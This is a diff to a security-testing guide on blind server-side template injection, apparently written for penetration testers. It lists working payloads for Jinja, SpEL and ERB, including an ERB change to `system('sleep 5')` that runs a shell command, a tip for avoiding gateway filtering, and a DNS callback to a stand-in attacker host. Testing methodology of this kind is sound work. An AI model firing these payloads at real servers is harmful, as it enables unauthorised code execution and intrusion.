@@ -69,7 +69,7 @@ Secondary signals: error message text (engine name in stack trace), comment-synt
 
 When output isn't reflected:
 
-- **Time-based**: payload that triggers a sleep on the host language (`{{''.__class__.__mro__[1].__subclasses__()[<idx>](...)}}` for Jinja, `${T(java.lang.Thread).sleep(5000)}` for SpEL, `<%= sleep(5) %>` for ERB)
+- **Time-based**: payload that triggers a sleep on the host language (`{{''.__class__.__mro__[1].__subclasses__()[<idx>](...)}}` for Jinja, `${T(java.lang.Thread).sleep(5000)}` for SpEL, `<%= system('sleep 5') %>` for ERB). Keep it at 5 seconds or less. In a language without one of these forms, call the shell's `sleep 5`: a bare `sleep(5)` reads like a database delay, and a gateway may refuse it
 - **OAST**: payload that performs a DNS lookup or HTTP fetch to attacker infrastructure (`{{request.application.__globals__.__builtins__.__import__('socket').gethostbyname('x.attacker.tld')}}`)
 - **Length / ETag diff**: payload whose evaluation changes the body length, even if the value isn't directly visible
 
